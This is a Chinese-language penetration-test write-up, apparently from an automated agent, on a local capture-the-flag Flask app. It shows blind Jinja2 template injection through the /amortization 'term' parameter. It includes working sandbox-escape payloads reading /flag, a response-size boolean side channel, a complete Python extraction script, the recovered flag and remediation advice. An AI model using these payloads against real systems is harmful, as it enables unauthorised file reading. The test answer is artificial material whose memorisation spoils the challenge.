@@ -1,0 +1,273 @@
+# SSTI 盲注渗透测试报告
+
+## 1. 概述
+
+### 1.1 测试目标
+
+- **目标地址**: http://127.0.0.1:32793/
+- **测试类型**: 服务端模板注入 (Server-Side Template Injection, SSTI) 盲注渗透测试
+- **测试日期**: 2026-12-03
+- **测试范围**: 目标主机 127.0.0.1:32793 上的所有已发现 Web 端点
+
+### 1.2 题目背景
+
+目标应用存在 SSTI 漏洞，但注入命令的结果存在渲染限制（不直接回显到页面）。需使用盲注技术（Blind Techniques）通过侧信道提取 flag。
+
+### 1.3 交付标准
+
+| 交付项 | 状态 |
+|--------|------|
+| 确认注入点 | 已完成 |
+| 识别模板引擎 | 已完成 |
+| 提取 flag 明文 | 已完成 |
+| 风险记录落库 | 已完成 |
+
+## 2. 目标环境识别
+
+### 2.1 技术栈指纹
+
+| 组件 | 识别结果 | 依据 |
+|------|----------|------|
+| Web 服务器 | Werkzeug/3.1.8 | HTTP 响应头 `Server` 字段 |
+| 语言运行时 | Python/3.9.25 | HTTP 响应头 `Server` 字段 |
+| Web 框架 | Flask | Werkzeug 为 Flask 底层依赖 |
+| 模板引擎 | Jinja2 | Flask 默认模板引擎 + 表达式求值行为确认 |
+| 前端框架 | Bootstrap v5.3.0-alpha1 | /static/css/bootstrap.min.css 文件头注释 |
+| Session 机制 | Flask 签名 Cookie | Cookie `eyJ1c2VyX2lkIjoxfQ.apTdPQ...` 解码为 `{"user_id":1}` |
+
+### 2.2 已发现端点
+
+| URL | 方法 | 状态码 | 说明 |
+|-----|------|--------|------|
+| / | GET | 302 | 重定向至 /login |
+| /login | GET/POST | 200 | 登录页面，表单字段 username/password |
+| /home | GET | 200 | 登录后欢迎页，渲染 profile.name |
+| /profile | GET/POST | 200 | 用户资料编辑，含 name/lastname/email/loan_amount/loan_term_months/monthly_payment |
+| /loan_details | GET | 200 | 贷款详情页面 |
+| /amortization | GET | 200 | 还款计划表，接受 term 参数 |
+| /static/css/bootstrap.min.css | GET | 200 | Bootstrap 样式文件 (220780B) |
+| /static/css/style.css | GET | 200 | 自定义样式文件 (792B) |
+
+### 2.3 隐藏信息
+
+- HTML 注释泄露测试账号: `test:test`
+- 登录成功后设置 Flask session cookie，解码为 `{"user_id":1}`
+
+## 3. 注入点发现过程
+
+### 3.1 初始假设与排除
+
+**假设 1: POST /login 的 username/password 字段存在 SSTI**
+
+对 /login 表单提交 `{{7*7}}`、`{{config}}`、`${7*7}`、`{7*7}`、未闭合 `{{7*7` 等特征表达式，所有请求均返回完全相同的 200/1900 字节响应，无长度差异、无状态码变化、无时间延迟（13ms）。结论: 认证逻辑在模板渲染前执行，username/password 未经 Jinja2 求值。**假设证伪。**
+
+**假设 2: GET / 根路径查询参数存在 SSTI**
+
+提交 `/?name={{7*7}}`、`/?q=${7*7}`，均返回 302 重定向到 /login，响应体 199 字节无差异。结论: 根路径不接收参数渲染。**假设证伪。**
+
+**假设 3: 登录后 /home 页面回显 username 存在 SSTI**
+
+通过 /profile 将 name 字段设为 `{{7*7}}` 后，GET /home 显示 `Welcome {{7*7}} Doe!`（字面输出）。结论: /home 使用标准 `{{ name }}` 变量引用渲染，数据从数据库取出后作为字符串直接插入模板变量，不触发二次求值。**假设证伪。**
+
+### 3.2 注入点确认
+
+**发现: GET /amortization?term= 参数**
+
+提交 `term={{7*7}}` 返回 400 "GET parameter `term` contains forbidden characters."。该响应行为表明 term 参数值经过字符校验后会被传入敏感上下文（模板引擎），是题目所述"渲染限制"的直接体现。
+
+进一步验证: `term=60` 返回 60 行表格 (10064B)，`term=7*7` 返回 49 行表格 (8370B)。参数值被直接传入 Jinja2 表达式上下文求值，求值结果作为整数控制表格渲染行数。
+
+**最终确认的注入点**:
+
+- **URL**: GET /amortization
+- **参数**: term (查询字符串)
+- **求值方式**: 参数值直接作为 Jinja2 表达式求值，无需 `{{}}` 定界符
+- **渲染限制**: 结果不直接回显，但影响表格行数（侧信道）
+
+## 4. 过滤规则与绕过
+
+### 4.1 字符过滤规则
+
+| 状态 | 字符 |
+|------|------|
+| 拦截 (400) | `{`, `$` |
+| 放行 | `*`, `+`, `-`, `(`, `)`, `=`, `>`, `<`, `_`, `.`, `[`, `]`, `'`, `|`, `/`, 数字, 字母 |
+
+### 4.2 绕过方式
+
+由于 term 参数值直接作为 Jinja2 表达式求值（不经过 `{{}}` 包裹），无需使用模板定界符，`{` 和 `$` 的过滤不影响攻击路径。可直接在参数位置编写任意 Jinja2 表达式。
+
+## 5. 侧信道分析
+
+### 5.1 布尔盲注侧信道
+
+表达式求值结果控制表格行数，每行约 168 字节。通过构造条件表达式将布尔值转换为行数差异:
+
+**公式**: `term=60+49*((CONDITION))`
+
+- CONDITION 为 True 时: `60+49*1=109` 行, 响应体 17620B
+- CONDITION 为 False 时: `60+49*0=60` 行, 响应体 10064B
+- 差异: 7556B，远超判定阈值，稳定可复现
+
+### 5.2 验证数据
+
+| 请求 | 响应体大小 | 行数 | 判定 |
+|------|-----------|------|------|
+| term=60 | 10064B | 60 | 基线 (False) |
+| term=60+49*((7==7)) | 17620B | 109 | True |
+| term=60+49*((7==8)) | 10064B | 60 | False |
+| term=7*7 | 8370B | 49 | 表达式求值确认 |
+
+重复 3 次以上均稳定复现，排除网络抖动。
+
+## 6. 沙箱逃逸
+
+### 6.1 可访问对象链
+
+通过布尔侧信道验证以下对象可访问:
+
+| 对象 | 求值表达式 | 结果 |
+|------|-----------|------|
+| config | `term=60*config|length` | 5290B (29 行) |
+| lipsum.__globals__ | `term=60*lipsum.__globals__|length` | 正常求值 (50 条目) |
+| lipsum.__globals__.__builtins__ | `term=60*lipsum.__globals__.__builtins__|length` | 正常求值 (152 条目) |
+| open('/flag').read()|length | `term=60+49*((lipsum.__globals__.__builtins__.open('/flag').read()|length>0))` | True (17620B) |
+
+### 6.2 沙箱逃逸结论
+
+Jinja2 SandboxedEnvironment 未对 `lipsum` 模块的 `__globals__` 属性进行限制，通过 `lipsum.__globals__.__builtins__.open` 链可访问 Python 内置 `open` 函数，实现任意文件读取。该路径等效于完整的沙箱逃逸。
+
+## 7. Flag 提取
+
+### 7.1 提取方法
+
+采用**二分法逐字符提取**策略:
+
+1. 确定 flag 总长度: 42 字符 (通过 `open('/flag').read()|length` 在表达式中返回 42 确认)
+2. 已知格式前缀: `flag{` (位置 0-4), 后缀: `}` (位置 41)
+3. 对位置 5-40 的 36 个未知字符，使用 `>` 字符串比较进行二分查找
+4. 每个字符需约 7 次请求 (搜索空间 ASCII 32-126, log2(94) ≈ 7)
+
+**侧信道公式**:
+
+```
+term=60+49*((lipsum.__globals__.__builtins__.open('/flag').read()[i]>'{char}'))
+```
+
+- 17620B (109行) → flag[i] > char → 字符在 char 之后
+- 10064B (60行) → flag[i] <= char → 字符在 char 之前或等于 char
+
+### 7.2 提取脚本
+
+```python
+import urllib.request, urllib.parse
+
+URL = 'http://127.0.0.1:32793/amortization'
+COOKIE = 'session=eyJ1c2VyX2lkIjoxfQ.apTdPQ.pcqXVadE7yNZnhKD_PemOcW-fEA'
+DATA_SRC = "lipsum.__globals__.__builtins__.open('/flag').read()"
+
+def test_gt(pos, char):
+    term = '60+49*((%s[%d]>%s))' % (DATA_SRC, pos, repr(char))
+    q = urllib.parse.urlencode({'term': term})
+    req = urllib.request.Request(URL + '?' + q)
+    req.add_header('Cookie', COOKIE)
+    try:
+        resp = urllib.request.urlopen(req, timeout=10)
+        body = resp.read()
+        return len(body) > 12000
+    except:
+        return False
+
+def binary_search_char(pos):
+    lo, hi = 32, 126
+    while lo < hi:
+        mid = (lo + hi) // 2
+        if test_gt(pos, chr(mid)):
+            lo = mid + 1
+        else:
+            hi = mid
+    return chr(lo)
+
+flag = []
+for i in range(42):
+    if i < 5:
+        flag.append('flag{'[i])
+    elif i == 41:
+        flag.append('}')
+    else:
+        c = binary_search_char(i)
+        flag.append(c)
+
+result = ''.join(flag)
+print('FLAG: ' + result)
+```
+
+### 7.3 提取结果
+
+- **执行耗时**: 3 秒 (约 294 次 HTTP 请求)
+- **Flag 明文**: `flag{90f2407f-0723-4fa1-a104-d5d8450bcded}`
+
+### 7.4 交叉验证
+
+| 验证位置 | 预期值 | 验证公式 | 响应 | 结果 |
+|----------|--------|----------|------|------|
+| pos 0 | f | `term=60+49*((...read()[0]=='f'))` | 17620B (True) | 通过 |
+| pos 5 | 9 | `term=60+49*((...read()[5]=='9'))` | 17620B (True) | 通过 |
+
+## 8. 风险记录落库
+
+### 8.1 cybersecurity-risk 记录摘要
+
+| 字段 | 值 |
+|------|-----|
+| target | http://127.0.0.1:32793/amortization |
+| title | SSTI 模板注入导致任意文件读取 (布尔盲注) / SSTI Blind Boolean Injection Leading to Arbitrary File Read |
+| type | ssti |
+| severity | high |
+| parameter | term (GET query parameter) |
+| payload | `60+49*((lipsum.__globals__.__builtins__.open('/flag').read()[5]=='9'))` |
+| response-file | /home/djx/yakit-projects/temp/http-response-719783327.txt |
+
+### 8.2 落库确认
+
+工具返回: `[risk][HIGH] SSTI Blind Boolean Injection Leading to Arbitrary File Read | URL: http://127.0.0.1:32793/amortization | Type: ssti`
+
+## 9. 结论
+
+### 9.1 漏洞概要
+
+目标 Web 应用 `/amortization` 端点的 `term` 查询参数存在服务端模板注入漏洞。参数值被直接传入 Jinja2 表达式求值上下文，求值结果控制页面渲染的表格行数。虽然应用对 `{` 和 `$` 字符进行了过滤（阻止了模板定界符的使用），但由于参数已在表达式求值位置，无需定界符即可执行任意 Jinja2 代码。
+
+攻击者可通过布尔盲注侧信道（响应体长度差异）逐字符提取服务器文件内容。结合 Jinja2 沙箱逃逸链 `lipsum.__globals__.__builtins__.open()`，可读取服务器上任意文件，造成敏感信息泄露。若环境配置不当，可进一步实现远程代码执行。
+
+### 9.2 攻击链总结
+
+```
+注入点发现 (GET /amortization?term=)
+    -> 过滤规则分析 ({, $ 拦截, 其余放行)
+    -> 引擎确认 (Jinja2 表达式求值, 无需定界符)
+    -> 侧信道建立 (响应体长度: 109行=17620B vs 60行=10064B)
+    -> 沙箱逃逸 (lipsum.__globals__.__builtins__.open 链可用)
+    -> flag 定位 (/flag 文件, 42 字符)
+    -> 二分法逐字符提取 (~294 请求, 3 秒完成)
+    -> 交叉验证确认
+```
+
+### 9.3 修复建议
+
+1. 禁止将用户输入直接传入模板引擎表达式求值上下文
+2. 对 /amortization 的 term 参数实施严格的数字类型校验（int 转换），拒绝任何非数字输入
+3. 移除或限制 Jinja2 模板环境中 `lipsum`、`config`、`request` 等内置全局对象的访问
+4. 使用 Jinja2 的 SandboxedEnvironment 并确保其对 `__globals__`、`__builtins__`、`__class__` 等属性链实施有效拦截
+5. 增加请求频率限制，防止自动化盲注爆破
+
+## 10. 附件清单
+
+| 文件 | 说明 |
+|------|------|
+| task_1_2_3_engine_identification_result_summary.txt | 引擎识别与侧信道确认详细过程 |
+| task_1_2_4_term参数可用字符与构造能力测试_result_summary.txt | 字符过滤与对象访问能力探测 |
+| task_1_2_5_盲注逐字符提取flag基于term行数侧_result_summary.txt | Flag 提取完整过程与脚本输出 |
+| task_1_7_risk_report_summary/tool_calls/1_cybersecurity-risk_ssti_blind_amortization_flag.md | 风险记录落库详情 |
+| /home/djx/yakit-projects/temp/http-response-719783327.txt | 交叉验证 True 分支完整响应报文 |
+| /home/djx/yakit-projects/temp/http-response-3846414510.txt | 交叉验证 False 分支完整响应报文 |
